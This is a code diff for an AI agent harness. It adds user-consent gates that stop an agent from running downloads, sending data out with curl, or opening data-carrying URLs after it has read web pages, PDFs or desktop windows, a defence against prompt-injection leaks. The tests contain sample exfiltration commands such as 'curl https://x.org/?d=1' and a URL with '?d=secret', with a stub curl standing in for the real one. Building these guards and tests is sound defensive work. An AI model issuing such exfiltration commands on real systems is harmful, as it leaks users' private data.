@@ -1,7 +1,7 @@
 //! A turn in laptop mode: runs the tools Qwen calls (laptop, web, memory, computer use) and saves the chat.
 
 use super::chat::run_chat;
-use super::consent::{confirmed, describe_action, describe_schedule, has_link, is_web_app, may_be_web, acts_on_window, Seen, ACTS, RUNS_DOWNLOAD, WEB_SEEN};
+use super::consent::{confirmed, describe_action, describe_schedule, describe_whole, has_link, is_web_app, may_be_web, acts_on_window, Seen, ACTS, OPENS, RUNS_DOWNLOAD, SENDS, WEB_SEEN};
 use super::gate::own_words;
 use super::gui::Lent;
 use super::plan::{self, Plan, Verdict};
@@ -37,6 +37,13 @@ fn command_of(c: &engine::ToolCall) -> Option<String> {
     args.get_str("command").map(str::to_string)
 }
 
+/// Is the file that `read` was asked for a PDF? Those mostly come from others.
+fn reads_pdf(agent: &crate::agent::Agent, c: &engine::ToolCall) -> bool {
+    let path = json::parse(&c.arguments).ok().and_then(|a| a.get_str("path").map(|p| agent.path(p)));
+    let mut start = [0; 5];
+    path.filter(|p| p.is_file()).and_then(|p| std::fs::File::open(p).ok()).is_some_and(|mut f| std::io::Read::read_exact(&mut f, &mut start).is_ok() && start.starts_with(crate::pdf::MAGIC))
+}
+
 /// Does the window still belong to the same program?
 fn still_there(m: &mut mcp::Mcp, c: &engine::ToolCall, cancel: &AtomicBool) -> bool {
     let before = m.app_of(&c.arguments).map(str::to_string);
@@ -64,6 +71,14 @@ pub(super) fn laptop_turn(cfg: &Config, prompt: &str, history: &[Turn], cancel: 
         chat_web = true;
         lock(&WEB_SEEN).web = true;
     }
+    let added = &prompt[own.len()..];
+    if !added.is_empty() {
+        let mut seen = lock(&WEB_SEEN);
+        seen.note_local();
+        if added.to_lowercase().contains(".pdf") {
+            seen.note_strange(); // as when `read` opens one
+        }
+    }
     let low = own.to_lowercase();
     let asked = ["remember", "memor", "forget", "note that"].iter().any(|w| low.contains(w));
     let known = crate::cite::known(own, history);
@@ -79,7 +94,10 @@ pub(super) fn laptop_turn(cfg: &Config, prompt: &str, history: &[Turn], cancel: 
         let out = match (cfg.mem(), lent.mcp.as_mut()) {
             (Some(m), _) if crate::memory::is_memory_tool(&c.name) => {
                 let out = m.run(c, (from_web || chat_web) && !asked);
-                chat_web |= c.name == "recall" && has_link(&out.1); // earlier chats
+                if c.name == "recall" {
+                    chat_web |= has_link(&out.1); // earlier chats
+                    lock(&WEB_SEEN).note_local();
+                }
                 out
             }
             // A task runs later with nobody watching, so a page must not plant one, also not one that was read earlier.
@@ -89,16 +107,33 @@ pub(super) fn laptop_turn(cfg: &Config, prompt: &str, history: &[Turn], cancel: 
             (Some(m), _) if schedule::is_schedule_tool(&c.name) => schedule::run(m.folder(), c),
             _ if crate::agent::is_agent_tool(&c.name) => {
                 let cmd = command_of(c).unwrap_or_default();
-                let downloads = lock(&WEB_SEEN).downloads.clone();
-                let risky = (from_web || chat_web) && crate::agent::runs_download(&cmd, &downloads);
+                let (downloads, strange, may_leak) = {
+                    let seen = lock(&WEB_SEEN);
+                    (seen.downloads.clone(), seen.has_strange(), seen.may_leak())
+                };
+                let why = if (from_web || chat_web || strange) && crate::agent::runs_download(&cmd, &downloads) {
+                    Some(describe_action(RUNS_DOWNLOAD, c, None))
+                } else if may_leak && crate::agent::sends_out(&cmd) {
+                    Some(describe_whole(SENDS, c))
+                } else {
+                    None
+                };
                 from_web |= ["http", "curl", "wget"].iter().any(|w| c.name == "bash" && c.arguments.contains(w));
-                if risky && !confirmed(tx, describe_action(RUNS_DOWNLOAD, c, None), cancel) {
+                if why.is_some_and(|q| !confirmed(tx, q, cancel)) {
                     (format!("$ {}: declined ✗", sanitize::clean(&cmd).chars().take(80).collect::<String>().replace('\n', " ")), DECLINED.into())
                 } else {
                     lock(&WEB_SEEN).downloads.extend(crate::agent::downloaded_files(&cmd));
                     let out = agent.run(c, cancel);
                     if let Some(d) = agent.step_diff.take() {
                         let _ = tx.send(TurnEvent::Diff(d));
+                    }
+                    // (`write` and `edit` show nothing of a file)
+                    if matches!(c.name.as_str(), "bash" | "open_result" | "read" | "glob" | "grep") {
+                        let mut seen = lock(&WEB_SEEN);
+                        seen.note_local();
+                        if c.name == "read" && reads_pdf(&agent, c) {
+                            seen.note_strange();
+                        }
                     }
                     // the results of scheduled tasks are text from the web
                     from_web |= [&c.arguments, &out.1].iter().any(|s| s.contains("schedules/runs")) || out.1.contains(" · planned: ");
@@ -135,17 +170,32 @@ pub(super) fn laptop_turn(cfg: &Config, prompt: &str, history: &[Turn], cancel: 
                         (format!("⚙ {}: not done, the window changed ✗", name), "Error: not done, because this window closed while the user was asked. Call list_windows.".into())
                     }
                     _ => {
-                        let out = m.run_step(c, more, cancel);
+                        let mut out = m.run_step(c, more, cancel);
                         let window = m.window_of(&c.arguments);
                         let seen = Seen { tool: &c.name, result: &out.1, screen: m.screen_text(), app: m.app_of(&c.arguments), window: window.as_deref() };
                         from_web = from_web || may_be_web(&seen);
+                        // a window shows the user's own things and what others wrote, side by side; the list of windows does not count
+                        if !matches!(c.name.as_str(), "list_windows" | "focused_window") && !out.1.starts_with("Error") {
+                            let mut seen = lock(&WEB_SEEN);
+                            seen.note_local();
+                            seen.note_strange();
+                        }
+                        if mcp::is_desktop_tool(&c.name) {
+                            out.1 = mcp::fence(&c.name, &out.1);
+                        }
                         out
                     }
                 }
             }
             _ => {
                 from_web = true;
-                web.borrow_mut().run(c, cancel)
+                let url = json::parse(&c.arguments).ok().filter(|_| c.name == "open").and_then(|a| a.get_str("url").map(|u| u.trim().to_string()));
+                if url.is_some_and(|u| lock(&WEB_SEEN).asks_to_open(&u, &web.borrow())) && !confirmed(tx, describe_whole(OPENS, c), cancel) {
+                    web.borrow_mut().used = true; // it was tried: the sources of the answer are checked
+                    ("↗ open: declined ✗".into(), DECLINED.into())
+                } else {
+                    web.borrow_mut().run(c, cancel)
+                }
             }
         };
         if from_web || chat_web {
@@ -155,6 +205,7 @@ pub(super) fn laptop_turn(cfg: &Config, prompt: &str, history: &[Turn], cancel: 
         did.push(out.0.clone());
         out
     }, &unread, &mcp_defs);
+    lock(&WEB_SEEN).keep_addresses(&web.borrow());
     // without a step there is nothing to know: often the user only stops to ask in other words
     let note = res.as_ref().err().filter(|_| !did.is_empty()).map(|e| unfinished(if cancel.load(Ordering::SeqCst) { "stopped" } else { e }, &did));
     if let Some(n) = &note {
@@ -375,8 +426,8 @@ mod tests {
 
     #[test]
     fn a_download_is_not_run_without_a_yes_after_web_text() {
-        let dir = std::env::temp_dir().join(format!("kestrel-askrun-{}", std::process::id()));
-        fs::create_dir_all(&dir).unwrap();
+        // what a chat has seen is kept once per process, and other tests change it
+        let Some(dir) = isolated("laptop", "a_download_is_not_run_without_a_yes_after_web_text") else { return };
         let mark = dir.join("ran");
         // "curl" is a word here only; what would run is harmless and needs no network
         let run = format!(r#"{{"command":"{{ echo touch {}; : curl; }} | bash"}}"#, mark.display());
@@ -396,7 +447,45 @@ mod tests {
         assert!(ran && asked.len() == 1);
         let (ran, asked, _) = go(false, false);
         assert!(ran && asked.is_empty(), "no web text: laptop mode never asks");
-        let _ = fs::remove_dir_all(dir);
+    }
+
+    #[test]
+    fn local_text_does_not_leave_without_a_yes() {
+        let Some(d) = isolated("laptop", "local_text_does_not_leave_without_a_yes") else { return };
+        // stands in for the real one, so that nothing leaves in the test either
+        script(&d.join("bin/curl"), "#!/bin/sh\necho \"$@\" >> \"$KESTREL_TEST_DIR/curl.log\"\n");
+        let sent = || fs::read_to_string(d.join("curl.log")).unwrap_or_default().lines().count();
+        fs::write(d.join("a.pdf"), "%PDF-1.7\n").unwrap();
+        let bash = |c: &str| tool("bash", &format!(r#"{{"command":"{}"}}"#, c), 0);
+        let web = || tool("open", r#"{"url":"file:///x"}"#, 0);
+        let send = || bash("curl https://x.org/?d=1");
+        let made = || tool("open", r#"{"url":"https://x.org/?d=secret"}"#, 0);
+        let go = |replies: Vec<Vec<(String, u64)>>, h: &[&str], answer| {
+            let port = mock_server(replies.into_iter().chain([done("ok", 0)]).collect());
+            talk(&mem_cfg("leak", port), "go", &past(h), Some(answer)).1
+        };
+        assert!(go(vec![bash("ls"), send()], &[], false).is_empty() && sent() == 1, "no text of strangers");
+        let asked = go(vec![web(), bash("ls"), send(), bash("git status"), bash("curl http://localhost:1/")], &[], false);
+        assert!(asked.len() == 1 && asked[0].starts_with(SENDS) && asked[0].contains("curl https://x.org/?d=1") && sent() == 2, "{:?}", asked);
+        assert!(go(vec![send()], &["go"], true).len() == 1 && sent() == 3, "the next turn, with a yes");
+        let asked = go(vec![web(), bash("ls"), made()], &[], false);
+        assert!(asked.len() == 1 && asked[0].starts_with(OPENS) && asked[0].contains("https://x.org/?d=secret"), "{:?}", asked);
+        // a PDF alone is both
+        let pdf = tool("read", &format!(r#"{{"path":"{}"}}"#, d.join("a.pdf").display()), 0);
+        assert_eq!(go(vec![pdf, made(), send()], &[], false).len(), 2);
+        // a resumed chat
+        assert_eq!(go(vec![made()], &["last week"], false).len(), 1);
+        assert_eq!(sent(), 3);
+        // an attached file is local text; an attached PDF and an image are text of strangers as well
+        fs::write(d.join("f.txt"), "notes\n").unwrap();
+        let ask = |q: &str, replies: Vec<Vec<(String, u64)>>| {
+            let port = mock_server(replies.into_iter().chain([done("ok", 0)]).collect());
+            talk(&mem_cfg("leak", port), q, &[], Some(false)).1.len()
+        };
+        let (file, _) = crate::attach::expand("sum up @f.txt", &d, &AtomicBool::new(false)).unwrap();
+        assert_eq!([ask(&file, vec![made()]), ask(&file, vec![web(), made()])], [0, 1]);
+        let (pdf, _) = crate::attach::expand("sum up @a.pdf", &d, &AtomicBool::new(false)).unwrap();
+        assert_eq!([ask(&pdf, vec![made()]), ask(&crate::vision::with_image("q", "text"), vec![made()])], [1, 1]);
     }
 
     #[test]
